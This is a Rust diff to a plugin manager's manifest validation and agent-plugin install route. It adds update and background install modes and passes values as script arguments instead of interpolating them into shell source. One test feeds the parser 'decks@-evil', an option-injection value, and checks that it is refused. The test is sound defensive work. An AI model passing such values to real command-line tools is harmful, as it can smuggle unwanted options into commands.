 #[derive(Deserialize, Debug, Clone)]
@@ -474,9 +1277,19 @@ pub(crate) enum EventKind {
     FileChanged,
     JobFinished,
     SettingsChanged,
+    // 0.5 only (`validate`): a path `watch-hold` waited for is free.
+    HoldEnded,
 }
 
 impl EventKind {
+    /// Whether a build of `api` could hear it (that WIT's `event` variant).
+    fn heard_by(self, api: &str) -> bool {
+        match self {
+            EventKind::HoldEnded => !matches!(api, "0.1" | "0.2" | "0.3" | "0.4"),
+            other => api != "0.1" || other.in_v1(),
+        }
+    }
+
     /// Whether a 0.1 build could hear it (its WIT's `event` variant).
     fn in_v1(self) -> bool {
         matches!(
@@ -612,8 +1425,19 @@ pub(crate) fn validate(m: &Manifest) -> Result<(), String> {
             ));
         }
     }
+    if let Some(e) = m
+        .provides
+        .events
+        .iter()
+        .find(|e| *e == &EventKind::HoldEnded && !e.heard_by(&m.api))
+    {
+        return Err(format!(
+            "the event {e:?} needs api = \"0.5\" (a {} component can't hear it)",
+            m.api
+        ));
+    }
     if m.api == "0.1" {
-        if let Some(e) = m.provides.events.iter().find(|e| !e.in_v1()) {
+        if let Some(e) = m.provides.events.iter().find(|e| !e.heard_by("0.1")) {
             return Err(format!(
                 "the event {e:?} needs api = \"0.2\" (a 0.1 component can't hear it)"
             ));
@@ -632,7 +1456,14 @@ pub(crate) fn validate(m: &Manifest) -> Result<(), String> {
             );
         }
     }
+    if let Some(decl) = &m.web {
+        if m.api == "0.1" || m.api == "0.2" {
+            return Err("[web] needs api = \"0.3\"".into());
+        }
+        web::validate(decl)?;
+    }
     platform::validate(m)?;
+    capabilities::validate(m)?;
     // A 0.1 manifest can't declare [[tools]] (refused above), so this also
     // keeps provides.browser to 0.2.
     if let Some(program) = &m.provides.browser {
@@ -640,6 +1471,22 @@ pub(crate) fn validate(m: &Manifest) -> Result<(), String> {
             return Err(format!(
                 "provides.browser {program:?} must be a program one of its [[tools]] installs"
             ));
+        }
+    }
+    // The agent-side version reaches the card and is compared there, so a
+    // plain version only (and CLI-safe, like the id it travels with).
+    for (agent, req) in m
+        .requires
+        .agent_plugins
+        .iter()
+        .chain(m.recommends.agent_plugins.iter())
+    {
+        if let Some(v) = &req.version {
+            if !cli_safe(v) || semver::Version::parse(v).is_err() {
+                return Err(format!(
+                    "the {agent} plugin's version {v:?} is not a version like 1.2.0"
+                ));
+            }
         }
     }
     if let Some(release) = &m.release {
@@ -660,6 +1507,7 @@ pub(crate) fn parse_manifest(text: &str) -> Result<Manifest, String> {
     }
     let mut m = toml::from_str::<Manifest>(text).map_err(|e| format!("plugin.toml: {e}"))?;
     validate(&m)?;
+    capabilities::normalise(&mut m);
     m.caps = capabilities::Caps::of(&m);
     Ok(m)
 }
@@ -1020,6 +1868,51 @@ pub(crate) mod test_catalog {
         )
     }
 
+    /// The web views fixture (`plugins/test-web`): its own page, a library
+    /// for agents' pages, a declared host.
+    pub(crate) fn web() -> Arc<Manifest> {
+        add(
+            &dist_test_text("test-web/plugin.toml"),
+            dist_test_bytes("test-web/plugin.wasm"),
+        )
+    }
+
+    /// A 0.3 component (`plugins/test-api-0.3`, on the frozen 0.3 SDK): the
+    /// host's 0.3 world, served beside 0.4.
+    pub(crate) fn api03() -> Arc<Manifest> {
+        add(
+            &dist_test_text("test-api-03/plugin.toml"),
+            dist_test_bytes("test-api-03/plugin.wasm"),
+        )
+    }
+
+    /// A 0.4 component (`plugins/test-api-0.4`, on the frozen 0.4 SDK): the
+    /// host's 0.4 world, served beside 0.5 and 0.6.
+    pub(crate) fn api04() -> Arc<Manifest> {
+        add(
+            &dist_test_text("test-api-04/plugin.toml"),
+            dist_test_bytes("test-api-04/plugin.wasm"),
+        )
+    }
+
+    /// A 0.5 component (`plugins/test-api-0.5`, on the frozen 0.5 SDK): the
+    /// host's 0.5 world, served beside 0.6.
+    pub(crate) fn api05() -> Arc<Manifest> {
+        add(
+            &dist_test_text("test-api-05/plugin.toml"),
+            dist_test_bytes("test-api-05/plugin.wasm"),
+        )
+    }
+
+    /// The package fixture (`plugins/test-package`): package reads and
+    /// writes, holds, a `status/1` surface.
+    pub(crate) fn package() -> Arc<Manifest> {
+        add(
+            &dist_test_text("test-package/plugin.toml"),
+            dist_test_bytes("test-package/plugin.wasm"),
+        )
+    }
+
     /// The privileged fixture (`plugins/test-privileged`): programs, a
     /// tool download, a long agent tool.
     pub(crate) fn privileged() -> Arc<Manifest> {
@@ -1247,6 +2140,10 @@ pub(crate) fn manifest_json(state: &AppState, m: &Manifest) -> Value {
     }
     if let Some(fault) = &o.fault {
         v["fault"] = json!(fault);
+        // Additive: which fault this is, so a client never infers it. A
+        // catalog fault (`origin.fault`) is what the agent-plugin install
+        // route refuses on; a runtime one (`workspace_plugins`) is not.
+        v["fault_kind"] = json!("catalog");
     }
     v
 }
@@ -1356,7 +2253,8 @@ pub(crate) async fn list_plugins(State(state): State<Arc<AppState>>) -> Response
     .into_response()
 }
 
-/// An agent-plugin map on the wire: `[{agent, id, marketplace}]`.
+/// An agent-plugin map on the wire: `[{agent, id, marketplace, source,
+/// version, installable}]`.
 fn agent_plugins_json(map: &BTreeMap<String, AgentPluginReq>) -> Value {
     json!(map
         .iter()
@@ -1365,6 +2263,7 @@ fn agent_plugins_json(map: &BTreeMap<String, AgentPluginReq>) -> Value {
             "id": req.id,
             "marketplace": req.marketplace,
             "source": req.source,
+            "version": req.version,
             "installable": match crate::agents::AgentKind::parse(agent) {
                 Some(crate::agents::AgentKind::Claude | crate::agents::AgentKind::Codex) => true,
                 Some(crate::agents::AgentKind::Antigravity | crate::agents::AgentKind::Grok) => req.source.is_some(),
@@ -1418,6 +2317,7 @@ pub(crate) async fn workspace_plugins(
             if m.origin.fault.is_none() {
                 if let Some(fault) = state.plugin_runtime.fault(m, &id) {
                     v["fault"] = json!(fault);
+                    v["fault_kind"] = json!("runtime");
                 }
             }
             v["requires"] = agent_plugins_json(&m.requires.agent_plugins);
@@ -1544,6 +2444,7 @@ pub(crate) async fn put_workspace_plugin(
     // and a fault cleared (switching off and on is how the user retries a
     // faulted plugin).
     state.plugin_runtime.reset(&pid, &id);
+    web::forget(&state, &pid);
     crate::lock(&state.knowledge).forget_provider(&pid, Some(&id));
     // The switch is the moment agents' view changes: re-detect now so the
     // next connect answers from a fresh footprint.
@@ -1564,7 +2465,7 @@ pub(crate) async fn put_workspace_plugin(
             });
         }
     }
-    state.changes.notify_waiters();
+    releases::announce(&state);
     Json(json!({"workspace_id": id, "plugins_on": workspace.plugins_on})).into_response()
 }
 
@@ -1602,18 +2503,41 @@ pub(crate) struct InstallAgentBody {
     agent: String,
     /// Absent for older clients: preserve required-before-recommended selection.
     agent_plugin_id: Option<String>,
+    /// Run the agent's update of an installed copy instead of its install.
+    #[serde(default)]
+    update: bool,
+    /// Run it as a background job (`agent_install`) instead of in a visible
+    /// terminal: the answer is `{job}`, not `{session_id}`. An older daemon
+    /// ignores the field and answers a session; agents whose installs are
+    /// their own terminal actions (Antigravity, Grok) do too.
+    #[serde(default)]
+    background: bool,
 }
+
+/// The marketplace name an agent plugin id names (`name@marketplace`): what
+/// `marketplace update` / `upgrade` take. None when the id names none or it
+/// isn't safe to hand to the CLI.
+fn marketplace_name(id: &str) -> Option<&str> {
+    let (_, market) = id.split_once('@')?;
+    (cli_safe(market) && !market.contains('@')).then_some(market)
+}
+
+/// An update chimaera can't run with the agent's own commands.
+const UPDATE_IN_AGENT: &str = "Update this plugin in the agent.";
 
 pub(crate) fn bad_request(msg: impl Into<String>) -> Response {
     (StatusCode::BAD_REQUEST, Json(json!({"error": msg.into()}))).into_response()
 }
 
-/// POST /workspaces/{id}/plugins/{pid}/install {agent, agent_plugin_id?} — install the agent
-/// plugin this workbench plugin requires or recommends, with the AGENT's own
-/// plugin manager, in a visible terminal the user watches (chimaera never
-/// reimplements `claude plugin` / `codex plugin`). The session is theirs to
-/// read and close; the probe cache is invalidated when the command finishes,
-/// even while its terminal waits for the user to dismiss the result.
+/// POST /workspaces/{id}/plugins/{pid}/install {agent, agent_plugin_id?, update?, background?} — install
+/// the agent plugin this workbench plugin requires or recommends (or, with
+/// `update`, update the installed copy), with the AGENT's own plugin manager
+/// (chimaera never reimplements `claude plugin` / `codex plugin`). With
+/// `background` (claude and codex), the same script runs as a bounded job
+/// (`agent_install`) and the answer is `{job}`; otherwise in a visible
+/// terminal the user watches, `{session_id}`: the session is theirs to read
+/// and close; the probe cache is invalidated when the command finishes, even
+/// while its terminal waits for the user to dismiss the result.
 pub(crate) async fn install_requirement(
     State(state): State<Arc<AppState>>,
     AxPath((id, pid)): AxPath<(String, String)>,
@@ -1638,6 +2562,9 @@ pub(crate) async fn install_requirement(
         kind,
         crate::agents::AgentKind::Antigravity | crate::agents::AgentKind::Grok
     ) {
+        if body.update {
+            return bad_request(UPDATE_IN_AGENT);
+        }
         let Some(source) = req.source.clone() else {
             return bad_request("This plugin needs to declare an installation source for this agent. Manage it in the agent meanwhile.");
         };
@@ -1656,6 +2583,9 @@ pub(crate) async fn install_requirement(
         kind,
         crate::agents::AgentKind::Claude | crate::agents::AgentKind::Codex
     ) {
+        if body.update {
+            return bad_request(UPDATE_IN_AGENT);
+        }
         return bad_request("Plugin installation is unavailable for this agent.");
     }
     if !cli_safe(&req.id) || !cli_safe(&req.marketplace) {
@@ -1675,6 +2605,43 @@ pub(crate) async fn install_requirement(
             req.marketplace, req.id
         ));
     }
+    if body.background {
+        // A held plugin's manifest is not acted on: the same rule as its
+        // tools (`still_current`).
+        if m.origin.fault.is_some() || trust::hold(&state, &m).is_some() {
+            return (
+                StatusCode::CONFLICT,
+                Json(json!({"error": format!("{} can't run here now. Review it in Extensions first.", m.name)})),
+            )
+                .into_response();
+        }
+        // Before any preparation: one job per agent.
+        if let Some(answer) =
+            agent_install::join_or_refuse(&state, kind, &m.id, &req.id, body.update)
+        {
+            return answer;
+        }
+    }
+    let is_codex = kind == crate::agents::AgentKind::Codex;
+    // An update refreshes the plugin's marketplace first (claude `plugin
+    // marketplace update`, codex `plugin marketplace upgrade`): without it
+    // both answer from their last copy and find nothing newer (live, claude
+    // 2.1.331 and codex 0.164.0). Codex has no update command; its upgrade
+    // refreshes installed copies, and `add` again makes sure of it.
+    let market = marketplace_name(&req.id).unwrap_or("");
+    if body.update && is_codex && market.is_empty() {
+        return bad_request(UPDATE_IN_AGENT);
+    }
+    let scope = if body.update && !is_codex {
+        state.probes.claude_scope(&req.id).unwrap_or_default()
+    } else {
+        String::new()
+    };
+    let (mode, refresh_verb) = match (body.update, is_codex) {
+        (false, _) => ("install", ""),
+        (true, false) => ("update", "update"),
+        (true, true) => ("update", "upgrade"),
+    };
     let det = crate::launcher::detect(&state, kind, false).await;
     let bin = match det.path {
         Ok(bin) => bin,
@@ -1682,10 +2649,10 @@ pub(crate) async fn install_requirement(
             return (StatusCode::CONFLICT, Json(json!({"error": err}))).into_response();
         }
     };
-    let install_verb = if kind == crate::agents::AgentKind::Codex {
-        "add"
-    } else {
-        "install"
+    let install_verb = match (is_codex, body.update) {
+        (true, _) => "add",
+        (false, false) => "install",
+        (false, true) => "update",
     };
     let (usage, mut binaries) =
         match crate::runtime_retention::acquire(&state, Some(kind), vec![bin]).await {
@@ -1701,7 +2668,7 @@ pub(crate) async fn install_requirement(
     // Keep completion out of the untrusted PTY stream. The runtime directory
     // is private and the random, exclusively created marker is one byte at most.
     let (completion, prelude) = match tokio::task::spawn_blocking(move || {
-        let path = chimaera_core::runtime_dir().join(format!(
+        let path = prepare_state.runtime_dir().join(format!(
             "plugin-install-{}",
             chimaera_core::generate_token()
         ));
@@ -1740,33 +2707,60 @@ pub(crate) async fn install_requirement(
         .await
         .map(|dir| dir.to_string_lossy().into_owned())
         .unwrap_or_default();
+    // Login-shell wrap, like every agent spawn and the probes that found
+    // this CLI: an npm-installed agent (`#!/usr/bin/env node`) needs the
+    // user's PATH, which an app-launched daemon's own env lacks.
+    let argv = crate::launcher::wrap_login_shell(
+        &crate::launcher::login_shell(),
+        // Values are arguments, never interpolated shell source. Plugin
+        // names and executable paths can contain quotes or shell syntax.
+        vec![
+            "/bin/bash".to_string(),
+            "-c".to_string(),
+            include_str!("install-agent.sh").to_string(),
+            "chimaera-plugin-install".to_string(),
+            m.name.clone(),
+            agent.to_string(),
+            bin.to_string_lossy().into_owned(),
+            req.marketplace.clone(),
+            req.id.clone(),
+            install_verb.to_string(),
+            completion.to_string_lossy().into_owned(),
+            git_dir,
+            mode.to_string(),
+            refresh_verb.to_string(),
+            market.to_string(),
+            scope,
+        ],
+    );
+    if body.background {
+        // The same program, arguments and environment, without a PTY: its
+        // stdin is not a terminal, so the script never waits for Enter.
+        return agent_install::start(
+            state,
+            agent_install::Start {
+                kind,
+                plugin: m.id.clone(),
+                workspace_id: workspace.id.clone(),
+                agent_plugin_id: req.id.clone(),
+                update: body.update,
+                cwd: workspace.root.clone(),
+                argv,
+                env,
+                env_remove,
+                completion,
+                prelude,
+                usage,
+            },
+        )
+        .await;
+    }
     let opts = chimaera_pty::SpawnOpts {
         cwd: workspace.root.clone(),
-        name: Some(format!("install {} for {agent}", m.id)),
+        name: Some(format!("{mode} {} for {agent}", m.id)),
         cols: 100,
         rows: 24,
-        // Login-shell wrap, like every agent spawn and the probes that found
-        // this CLI: an npm-installed agent (`#!/usr/bin/env node`) needs the
-        // user's PATH, which an app-launched daemon's own env lacks.
-        command: Some(crate::launcher::wrap_login_shell(
-            &crate::launcher::login_shell(),
-            // Values are arguments, never interpolated shell source. Plugin
-            // names and executable paths can contain quotes or shell syntax.
-            vec![
-                "/bin/bash".to_string(),
-                "-c".to_string(),
-                include_str!("install-agent.sh").to_string(),
-                "chimaera-plugin-install".to_string(),
-                m.name.clone(),
-                agent.to_string(),
-                bin.to_string_lossy().into_owned(),
-                req.marketplace.clone(),
-                req.id.clone(),
-                install_verb.to_string(),
-                completion.to_string_lossy().into_owned(),
-                git_dir,
-            ],
-        )),
+        command: Some(argv),
         id: Some(session_id.clone()),
         env,
         env_remove,
@@ -1796,7 +2790,7 @@ pub(crate) async fn install_requirement(
                 watch_state.probes.changed();
                 watch_state.changes.notify_waiters();
             });
-            tracing::info!(workspace = %id, plugin = %pid, agent, "plugin requirement install started");
+            tracing::info!(workspace = %id, plugin = %pid, agent, mode, "plugin requirement install started");
             state.changes.notify_waiters();
             Json(json!({"session_id": info.id})).into_response()
         }
@@ -1974,6 +2968,13 @@ mod tests {
         );
     }
 
+    /// The newest published chimaera the lock has had to count on. The
+    /// lock ships inside the next release, so a pinned plugin may require
+    /// up to this and still run there; one that requires more counts on a
+    /// version nobody has seen published. Raise it only to a version that
+    /// is published, in the PR that pins the plugin that needs it.
+    const NEWEST_RELEASED: &str = "0.79.0";
+
     #[test]
     fn every_locked_release_is_what_the_lock_says() {
         for (l, m, toml, wasm) in locked_releases() {
@@ -2000,7 +3001,11 @@ mod tests {
                 "{id}: it updates from the repository the lock pins"
             );
             assert!(SERVED_APIS.contains(&m.api.as_str()), "{id}: api {}", m.api);
-            assert_eq!(gate(&m, "0.4.1"), None, "{id} runs on a released daemon");
+            assert_eq!(
+                gate(&m, NEWEST_RELEASED),
+                None,
+                "{id} runs on a released daemon"
+            );
             // What the maintainers approved it to do is what it can do:
             // `chimaera plugin caps` prints both for a release's manifest.
             assert_eq!(
@@ -2020,6 +3025,18 @@ mod tests {
                 );
             }
         }
+    }
+
+    #[test]
+    fn an_update_refreshes_only_a_named_safe_marketplace() {
+        assert_eq!(
+            marketplace_name("decks@chimaera-plugin-pptx"),
+            Some("chimaera-plugin-pptx")
+        );
+        assert_eq!(marketplace_name("decks"), None);
+        assert_eq!(marketplace_name("decks@"), None);
+        assert_eq!(marketplace_name("decks@-evil"), None);
+        assert_eq!(marketplace_name("a@b@c"), None);
     }
 
     #[test]
@@ -2415,7 +3432,7 @@ id = "future-kit"
 
     #[test]
     fn detect_needs_a_real_footprint_and_ignores_symlinks() {
-        let root = std::env::temp_dir().join(format!(
+        let root = chimaera_core::test_support::temp_path(format!(
             "chimaera-plugins-detect-{}-{}",
             std::process::id(),
             crate::timeline::now_ms()
